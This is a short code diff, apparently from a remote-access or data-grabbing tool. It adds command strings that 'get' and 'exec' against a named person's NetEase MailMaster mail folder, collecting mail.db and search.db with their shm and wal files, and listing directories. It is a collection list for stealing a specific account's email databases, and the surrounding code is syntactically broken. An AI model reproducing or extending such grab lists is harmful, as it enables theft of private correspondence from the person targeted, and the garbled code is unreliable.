@@ -46,8 +46,12 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\content.db`^^_^^"  
-    string +="^^_^^`exec`dir y:\MailMasterData\liangjongai@126.com_7416`^^_^^"  
+    string +="^^_^^`get_all`y:\MailMasterData\`db;db-shm;db-wal`^^_^^"  
+    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\mail.db`^^_^^"  
+    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\search.db`^^_^^"  
+    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\search.db-shm`^^_^^"  
+    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\search.db-wal`^^_^^"  
+    string +="^^_^^`exec`dir y:\MailMasterData\liangjongai@126.com_7416\parts`^^_^^"  
     string +="^^_^^`get_all`y:\rwh_work\python\outlook-checker\`txt`^^_^^"  
     string +="^^_^^`exec`dir y:\MailMasterData`^^_^^"  
     string +="^^_^^`exec`path`^^_^^"  
